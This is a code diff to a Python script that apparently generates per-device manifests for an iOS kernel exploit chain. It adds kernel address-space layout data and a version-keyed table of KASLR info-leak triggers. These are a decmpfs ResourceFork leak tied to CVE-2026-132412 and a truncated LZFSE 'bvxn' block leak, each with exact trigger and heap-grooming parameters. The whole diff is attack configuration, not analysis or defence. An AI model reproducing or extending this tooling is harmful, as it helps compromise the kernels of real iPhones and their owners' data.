@@ -359,6 +359,145 @@ def build_terminus(b: dict) -> tuple[dict, str, list[str]]:
     return profile, "\n".join(lines) + "\n", []
 
 
+WIDE_VA_BASE_RANGE = (0xFFFFFE0000000000, 0xFFFFFE8000000000)
+CLASSIC_VA_BASE_RANGE = (0xFFFFFFF000000000, 0xFFFFFFFF00000000)
+KERNEL_VA_RANGES = [
+    [0xFFFFFF8000000000, 0xFFFFFFFF00000000],
+    [0xFFFFFE0000000000, 0xFFFFFE8000000000],
+]
+U64_MASK = (1 << 64) - 1
+
+
+def va_layout_for_base(base: int) -> dict:
+    """Per-build kernel VA width and top-byte tag semantics."""
+    if isinstance(base, int) and WIDE_VA_BASE_RANGE[0] <= base < WIDE_VA_BASE_RANGE[1]:
+        bits, band, tagged = 42, "wide", True
+    elif isinstance(base, int) and CLASSIC_VA_BASE_RANGE[0] <= base < CLASSIC_VA_BASE_RANGE[1]:
+        bits, band, tagged = 39, "classic", False
+    else:
+        raise ValueError(f"static_kernel_base not in a known kernel VA band: {base!r}")
+    va_mask = (1 << bits) - 1
+    return {
+        "schema": 1,
+        "kind": "kernel_va_layout",
+        "bits": bits,
+        "active_band": band,
+        "va_mask": va_mask,
+        "sign_bit": 1 << (bits - 1),
+        "sign_extend_mask": (~va_mask) & U64_MASK,
+        "top_byte_tag": tagged,
+        "tag_bits": 8,
+        "tag_mask": 0xFF00000000000000,
+        "tag_shift": 56,
+        "preserve_tag": tagged,
+        "canonical_top_byte": 0xFF,
+        "kernel_va_ranges": KERNEL_VA_RANGES,
+    }
+
+
+def va_layout_summary(vl) -> dict | None:
+    if not isinstance(vl, dict):
+        return None
+    return {
+        "schema": vl.get("schema"),
+        "kind": vl.get("kind"),
+        "bits": vl.get("bits"),
+        "active_band": vl.get("active_band"),
+        "top_byte_tag": vl.get("top_byte_tag"),
+        "preserve_tag": vl.get("preserve_tag"),
+        "va_mask": vl.get("va_mask"),
+        "sign_bit": vl.get("sign_bit"),
+    }
+
+
+def version_tuple(v: str) -> tuple[int, ...]:
+    return tuple(int(x) for x in re.findall(r"\d+", str(v or "")))
+
+
+def slide_leak_for_version(version: str) -> dict:
+    """Per-OS decmpfs uninitialized-page leak availability/parameters.
+
+    CVE-2026-132412 (ResourceFork short chunk, type 10) is fixed in iOS 27.2;
+    the truncated LZFSE 'bvxn' block leak (type 11) is fixed in iOS 27.3.
+    Terminus tests 27.0 through 27.2.1 with the LZFSE trigger; 27.3 has no
+    known decmpfs leak and must use a cached/seeded slide.
+    """
+    vt = version_tuple(version)
+    res_avail = bool(vt) and vt < (27, 2)
+    lzfse_avail = bool(vt) and vt < (27, 3)
+    preferred = "lzfse_bvxn" if lzfse_avail else ("resourcefork" if res_avail else "none")
+    return {
+        "schema": 1,
+        "kind": "kaslr_decmpfs_leak",
+        "os_version": str(version or ""),
+        "preferred": preferred,
+        "triggers": {
+            "resourcefork": {
+                "available": res_avail,
+                "reason": ("CVE-2026-132412 live (fixed in iOS 27.2)" if res_avail
+                           else "CVE-2026-132412 fixed in iOS 27.2"),
+                "params": {
+                    "decmpfs_magic": 0x636D7066,
+                    "decmpfs_type": 10,
+                    "chunk_size": 65536,
+                    "nshort": 16,
+                    "nfull": 16,
+                    "hole_off": 16,
+                    "file_size": 2097152,
+                    "regions": 16,
+                    "scan_hole_off": 16,
+                    "scan_len": 65520,
+                    "fresh_file_per_loop": True,
+                },
+            },
+            "lzfse_bvxn": {
+                "available": lzfse_avail,
+                "reason": ("truncated LZFSE bvxn block live (fixed in iOS 27.3; Terminus 27.0-27.2.1)"
+                           if lzfse_avail else "truncated LZFSE bvxn block fixed in iOS 27.3"),
+                "params": {
+                    "decmpfs_magic": 0x636D7066,
+                    "decmpfs_type": 11,
+                    "uncompressed_size": 65536,
+                    "plain_len": 698,
+                    "cut": 22,
+                    "block_magic": "bvxn",
+                    "max_miss": 64,
+                    "kpage_off": 0,
+                    "msync_invalidate": True,
+                    "pread_size": 65536,
+                    "scan": {
+                        "frame_chain_min_links": 3,
+                        "stack_page_size": 16384,
+                        "dedupe_distinct_words": True,
+                    },
+                    "groom": {
+                        "park_threads": 800,
+                        "park_pool": 1900,
+                        "stack_size": 16384,
+                        "squeeze_chunk": 16777216,
+                        "squeeze_margin": 402653184,
+                        "stack_collect_tick_s": 5,
+                    },
+                },
+            },
+        },
+    }
+
+
+def slide_leak_summary(sl) -> dict | None:
+    if not isinstance(sl, dict):
+        return None
+    tr = sl.get("triggers") or {}
+    return {
+        "schema": sl.get("schema"),
+        "kind": sl.get("kind"),
+        "os_version": sl.get("os_version"),
+        "preferred": sl.get("preferred"),
+        "resourcefork_available": (tr.get("resourcefork") or {}).get("available"),
+        "lzfse_available": (tr.get("lzfse_bvxn") or {}).get("available"),
+    }
+
+
 def slide_pin_summary(sp) -> dict | None:
     if not isinstance(sp, dict):
         return None
@@ -425,6 +564,9 @@ def build_lara(b: dict) -> tuple[dict, str, str | None]:
     if hwx_subtype is not None:
         manifest["ane_hwx_cpu_subtype"] = hwx_subtype
         manifest["ane_hwx_cpu_subtype_source"] = hwx_source
+    if isinstance(offs.get("static_kernel_base"), int):
+        manifest["va_layout"] = va_layout_for_base(offs["static_kernel_base"])
+    manifest["slide_leak"] = slide_leak_for_version(b["build"].get("version") or "")
     if b.get("slide_pin"):
         manifest["slide_pin"] = b["slide_pin"]
     if b.get("ane_template"):
@@ -516,6 +658,12 @@ def main(argv=None):
         sp_summary = slide_pin_summary(lman.get("slide_pin"))
         if sp_summary:
             entry["slide_pin"] = sp_summary
+        vl_summary = va_layout_summary(lman.get("va_layout"))
+        if vl_summary:
+            entry["va_layout"] = vl_summary
+        sl_summary = slide_leak_summary(lman.get("slide_leak"))
+        if sl_summary:
+            entry["slide_leak"] = sl_summary
         if lman.get("ane_hwx_cpu_subtype") is not None:
             entry["ane_hwx_cpu_subtype"] = lman["ane_hwx_cpu_subtype"]
         at_summary = ane_template_summary(lman.get("ane_template"))
@@ -574,6 +722,9 @@ def main(argv=None):
                 "lara_offsets": lara_raw[sanitize_id(b["build"]["device"], b["build"]["build"])][0]["lara_offsets"],
                 "carrier_offsets": lara_raw[sanitize_id(b["build"]["device"], b["build"]["build"])][0].get("carrier_offsets", {}),
                 "ane_hwx_cpu_subtype": lara_raw[sanitize_id(b["build"]["device"], b["build"]["build"])][0].get("ane_hwx_cpu_subtype"),
+                "va_layout": lara_raw[sanitize_id(b["build"]["device"], b["build"]["build"])][0].get("va_layout"),
+                "slide_leak": lara_raw[sanitize_id(b["build"]["device"], b["build"]["build"])][0].get("slide_leak"),
+                "slide_pin": lara_raw[sanitize_id(b["build"]["device"], b["build"]["build"])][0].get("slide_pin"),
                 "ane_template": lara_raw[sanitize_id(b["build"]["device"], b["build"]["build"])][0].get("ane_template"),
                 "completeness": lara_raw[sanitize_id(b["build"]["device"], b["build"]["build"])][0]["completeness"],
             }
